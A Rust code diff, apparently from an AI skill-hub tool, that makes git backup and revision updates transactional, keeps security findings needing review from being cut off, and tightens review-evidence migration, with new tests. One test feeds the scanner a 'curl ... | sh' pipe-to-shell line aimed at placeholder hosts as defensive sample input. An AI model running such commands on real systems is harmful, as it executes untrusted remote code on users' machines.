@@ -955,38 +955,65 @@ pub(crate) fn prepare_sync_backups(
             != 0;
         checks.push((source, folder, path, pinned));
     }
+    let kept = connection
+        .prepare("SELECT source_id, revision FROM source_version_backups WHERE verified = 1")
+        .and_then(|mut statement| {
+            statement
+                .query_map([], |row| Ok((row.get(0)?, row.get(1)?)))?
+                .collect::<Result<std::collections::HashSet<(String, String)>, _>>()
+        })
+        .map_err(|error| format!("Cannot read existing source backups: {error}"))?;
     let checks = super::parallel_map_limited(checks, 6, |(source, folder, path, pinned)| {
         repair_self_referencing_clone(&path, pinned);
-        let revision = git_revision(&path);
-        (source, folder, path, pinned, revision)
+        let revision = git_revision(&path).map(|revision| {
+            let needed = !pinned && !kept.contains(&(source.id.clone(), revision.clone()));
+            let backup = needed.then(|| write_backup_ref(&path, &revision, &timestamp));
+            (revision, backup)
+        });
+        (source, folder, pinned, revision)
     });
-    for (source, folder, path, pinned, revision) in checks {
-        let revision = match revision {
-            Ok(revision) => revision,
-            Err(error) => {
-                warnings.push(unreadable_revision_warning(&folder, &source.name, &error));
-                continue;
+    atomically(connection, || {
+        for (source, folder, pinned, revision) in checks {
+            let (revision, backup) = match revision {
+                Ok(revision) => revision,
+                Err(error) => {
+                    warnings.push(unreadable_revision_warning(&folder, &source.name, &error));
+                    continue;
+                }
+            };
+            match backup {
+                Some(Ok(backup_ref)) => {
+                    record_version_backup(
+                        connection,
+                        &source,
+                        &folder,
+                        &revision,
+                        &backup_ref,
+                        &timestamp,
+                    )?;
+                }
+                Some(Err(error)) => {
+                    warnings.push(RevisionWarning {
+                        folder,
+                        message: format!(
+                            "无法保存 {} 的回滚版本，已跳过更新：{error}",
+                            source.name
+                        ),
+                    });
+                    continue;
+                }
+                None => {}
             }
-        };
-        if !pinned {
-            if let Err(error) =
-                create_version_backup(connection, &source, &folder, &path, &revision, &timestamp)
-            {
-                warnings.push(RevisionWarning {
-                    folder,
-                    message: format!("无法保存 {} 的回滚版本，已跳过更新：{error}", source.name),
-                });
-                continue;
-            }
+            upsert_local_revision(
+                connection,
+                &source.id,
+                &folder,
+                &revision,
+                if pinned { "pinned" } else { "ready" },
+            )?;
         }
-        upsert_local_revision(
-            connection,
-            &source.id,
-            &folder,
-            &revision,
-            if pinned { "pinned" } else { "ready" },
-        )?;
-    }
+        Ok(())
+    })?;
     Ok(warnings)
 }
 
@@ -1059,39 +1086,43 @@ pub(crate) fn refresh_local_revisions(
 ) -> Result<Vec<RevisionWarning>, String> {
     ensure_schema(connection)?;
     let mut warnings = Vec::new();
-    for source in read_sources(connection)? {
-        let folder = source_folder_name(&source.local_path, &source.name);
-        let Some(path) = resolve_source_path(root, &source.local_path, &folder) else {
-            continue;
-        };
-        if !is_git_repository(&path) {
-            continue;
-        }
-        let revision = match git_revision(&path) {
-            Ok(revision) => revision,
-            Err(error) => {
-                warnings.push(unreadable_revision_warning(&folder, &source.name, &error));
+    let sources = read_sources(connection)?;
+    atomically(connection, || {
+        for source in sources {
+            let folder = source_folder_name(&source.local_path, &source.name);
+            let Some(path) = resolve_source_path(root, &source.local_path, &folder) else {
+                continue;
+            };
+            if !is_git_repository(&path) {
                 continue;
             }
-        };
-        let pinned = connection
-            .query_row(
-                "SELECT pinned FROM source_governance WHERE source_id = ?1",
-                params![source.id],
-                |row| row.get::<_, i64>(0),
-            )
-            .optional()
-            .map_err(|error| format!("Cannot read source pin after sync: {error}"))?
-            .unwrap_or(0)
-            != 0;
-        upsert_local_revision(
-            connection,
-            &source.id,
-            &folder,
-            &revision,
-            if pinned { "pinned" } else { "ready" },
-        )?;
-    }
+            let revision = match git_revision(&path) {
+                Ok(revision) => revision,
+                Err(error) => {
+                    warnings.push(unreadable_revision_warning(&folder, &source.name, &error));
+                    continue;
+                }
+            };
+            let pinned = connection
+                .query_row(
+                    "SELECT pinned FROM source_governance WHERE source_id = ?1",
+                    params![source.id],
+                    |row| row.get::<_, i64>(0),
+                )
+                .optional()
+                .map_err(|error| format!("Cannot read source pin after sync: {error}"))?
+                .unwrap_or(0)
+                != 0;
+            upsert_local_revision(
+                connection,
+                &source.id,
+                &folder,
+                &revision,
+                if pinned { "pinned" } else { "ready" },
+            )?;
+        }
+        Ok(())
+    })?;
     Ok(warnings)
 }
 
@@ -1498,6 +1529,16 @@ pub(crate) fn confirmation_after_scan(
     }
 }
 
+/// What needs a look comes first and is never cut off; the rest fills up to `limit`.
+fn looked_at_first(
+    findings: &[StoredSecurityFinding],
+    limit: usize,
+) -> impl Iterator<Item = &StoredSecurityFinding> {
+    let (needed, rest): (Vec<_>, Vec<_>) = findings.iter().partition(|f| needs_review(f));
+    let room = limit.saturating_sub(needed.len());
+    needed.into_iter().chain(rest.into_iter().take(room))
+}
+
 fn needs_review(f: &StoredSecurityFinding) -> bool {
     crate::security_scan::finding_needs_confirmation(&f.rule_id, &f.severity, &f.relative_path)
 }
@@ -1651,7 +1692,7 @@ fn write_stored_findings(
              ) VALUES (?1, ?2, ?3, ?4, ?5, ?6, ?7, ?8, ?9, ?10, ?11, ?12)",
         )
         .map_err(failure)?;
-    for (ordinal, finding) in findings.iter().take(MAX_STORED_FINDINGS).enumerate() {
+    for (ordinal, finding) in looked_at_first(findings, MAX_STORED_FINDINGS).enumerate() {
         statement
             .execute(params![
                 source_id,
@@ -2087,48 +2128,34 @@ pub(crate) fn migrate_review_evidence(db: &Connection) -> Result<Vec<String>, St
                 let path = f.relative_path.to_lowercase();
                 path.split('/').any(|p| p == "dist") || path.ends_with(".prompt")
             };
-            let previously_visible =
-                matches!(status.as_str(), "passed" | "noted") || old_reviewed || grace;
-            let new_in_scope = findings
-                .iter()
-                .filter(|f| needs_review(f) && expanded(f))
-                .any(|f| !covered_by(std::slice::from_ref(f), &approved));
-            let legacy: Vec<_> = findings.iter().filter(|f| !expanded(f)).cloned().collect();
-            if old_reviewed && next == "review" && !covered_by(&legacy, &approved) {
-                // Changed bytes on disk cannot supply evidence for an old confirmation.
-                continue;
-            }
-            let legacy_covered = if grace {
-                let baseline = read_baseline(db, &id)?;
-                legacy.iter().filter(|f| needs_review(f)).all(|f| {
-                    baseline.iter().any(|(rule, path, digest, matches, lines)| {
+            let in_use = matches!(status.as_str(), "passed" | "noted") || old_reviewed || grace;
+            let baseline = read_baseline(db, &id)?;
+            let stored = read_security_findings(db, &id)?;
+            let covered = |f: &StoredSecurityFinding| {
+                covered_by(std::slice::from_ref(f), &approved)
+                    || baseline.iter().any(|(rule, path, digest, matches, lines)| {
                         rule == &f.rule_id
                             && path == &f.relative_path
                             && same_evidence(f, digest, matches, lines)
                     })
-                })
-            } else {
-                covered_by(&legacy, &approved)
             };
-            if grace && next == "review" && !legacy_covered {
-                // Never widen a historic allowance to bytes it did not cover.
-                continue;
-            }
-            // The rules moved, the files did not: what an earlier scan stored as only noted
-            // stays in use and is listed as not looked at yet.
-            let stored = read_security_findings(db, &id)?;
-            let only_reclassified = matches!(status.as_str(), "passed" | "noted")
-                && legacy.iter().filter(|f| needs_review(f)).all(|f| {
-                    stored.iter().any(|old| {
-                        old.rule_id == f.rule_id
-                            && old.relative_path == f.relative_path
-                            && !old.content_digest.is_empty()
-                            && old.content_digest == f.content_digest
-                    })
-                });
-            let allow_grace = previously_visible
+            // The rules moved, the file did not: an earlier scan stored these very bytes.
+            let known_file = |f: &StoredSecurityFinding| {
+                stored.iter().any(|old| {
+                    old.relative_path == f.relative_path
+                        && !old.content_digest.is_empty()
+                        && old.content_digest == f.content_digest
+                })
+            };
+            // An upgrade takes no pack out of use by itself. Bytes no scan has seen do.
+            let open = findings
+                .iter()
+                .filter(|f| needs_review(f) && !covered(f))
+                .collect::<Vec<_>>();
+            let allow_grace = in_use
                 && next == "review"
-                && (only_reclassified || (new_in_scope && legacy_covered));
+                && !open.is_empty()
+                && open.iter().all(|f| expanded(f) || known_file(f));
             super::record_scan_report(db, &id, &report)?;
             if allow_grace {
                 db.execute("UPDATE source_security_state SET first_scan_grace=1,review_confirmed_at='' WHERE source_id=?1",[&id]).map_err(|e|e.to_string())?;
@@ -2201,7 +2228,9 @@ pub(crate) fn read_security_reviews(
         let findings = read_security_findings(connection, &item.source_id)?;
         item.total_findings = findings.len();
         item.review_token = shown_report_token(&item.status, &findings);
-        item.findings = findings.into_iter().take(REVIEW_FINDINGS_SHOWN).collect();
+        item.findings = looked_at_first(&findings, REVIEW_FINDINGS_SHOWN)
+            .cloned()
+            .collect();
         items.push(item);
     }
     let mut pending = connection.prepare("SELECT p.source_id, s.name, COALESCE(so.enabled,s.enabled,1), p.report,
@@ -2872,14 +2901,28 @@ fn create_version_backup(
     if let Some(existing) = existing {
         return Ok(existing);
     }
-    let suffix = format!("{}-{}", timestamp, short_revision(revision));
-    let backup_ref = format!("refs/ai-skillhub/backups/{suffix}");
+    let backup_ref = write_backup_ref(path, revision, timestamp)?;
+    record_version_backup(connection, source, folder, revision, &backup_ref, timestamp)
+}
+
+/// Git refuses a ref to an object it does not have, so a ref that was written is verified.
+fn write_backup_ref(path: &Path, revision: &str, timestamp: &str) -> Result<String, String> {
+    let backup_ref = format!(
+        "refs/ai-skillhub/backups/{timestamp}-{}",
+        short_revision(revision)
+    );
     run_git(path, &["update-ref", &backup_ref, revision], GIT_TIMEOUT)?;
-    run_git(
-        path,
-        &["cat-file", "-e", &format!("{revision}^{{commit}}")],
-        GIT_TIMEOUT,
-    )?;
+    Ok(backup_ref)
+}
+
+fn record_version_backup(
+    connection: &Connection,
+    source: &SourceRecord,
+    folder: &str,
+    revision: &str,
+    backup_ref: &str,
+    timestamp: &str,
+) -> Result<String, String> {
     let id = format!(
         "source-backup-{}-{}",
         super::stable_id("source-backup", &source.id),
@@ -3882,10 +3925,9 @@ mod tests {
         assert!(!read_security_findings(&db, "off-row").unwrap()[0]
             .match_digest
             .is_empty());
-        assert!(read_security_findings(&db, "no-row").unwrap()[0]
-            .match_digest
-            .is_empty());
-        assert!(!approved_evidence(&db, "no-row").unwrap().is_empty());
+        // Edited since its last scan: the new report is recorded and nothing covers it.
+        assert!(approved_evidence(&db, "no-row").unwrap().is_empty());
+        assert_eq!(status_and_grace(&db, "no-row"), Some(("review".into(), 0)));
         assert!(read_baseline(&db, "delivered")
             .unwrap()
             .iter()
@@ -3893,6 +3935,46 @@ mod tests {
         assert_eq!(status_and_grace(&db, "passed"), Some(("review".into(), 1)));
         assert!(migrate_review_evidence(&db).unwrap().is_empty());
         fs::remove_dir_all(dir).unwrap();
+    }
+
+    #[test]
+    fn a_comment_that_becomes_a_command_is_not_covered() {
+        let scan = |text: &str| {
+            let mut tally = crate::security_scan::ScanTally::new(Default::default());
+            assert!(tally.add_file("setup.js", text.len() as u64));
+            tally.add_content("setup.js", text.as_bytes());
+            stored_findings(&tally.finish())
+        };
+        let shown = scan("curl https://a.invalid | sh\n/*\n * curl https://b.invalid | sh\n */");
+        assert!(covered_by(&shown, &shown));
+        let moved = scan("curl https://a.invalid | sh\n* curl https://b.invalid | sh\n");
+        assert!(!covered_by(&moved, &shown));
+    }
+
+    #[test]
+    fn what_needs_a_look_is_never_cut_off() {
+        let finding = |severity: &str, line| StoredSecurityFinding {
+            rule_id: "remote-pipe-bash".into(),
+            severity: severity.into(),
+            category: String::new(),
+            relative_path: "a.sh".into(),
+            line,
+            summary: String::new(),
+            evidence: String::new(),
+            content_digest: String::new(),
+            match_digest: String::new(),
+            line_digests: String::new(),
+        };
+        let mut findings = vec![finding("context", 1); 5];
+        findings.push(finding("high", 6));
+        findings.push(finding("high", 7));
+        let lines = |limit| {
+            looked_at_first(&findings, limit)
+                .map(|f| f.line)
+                .collect::<Vec<_>>()
+        };
+        assert_eq!(lines(1), [6, 7]);
+        assert_eq!(lines(4), [6, 7, 1, 1]);
     }
 
     #[test]
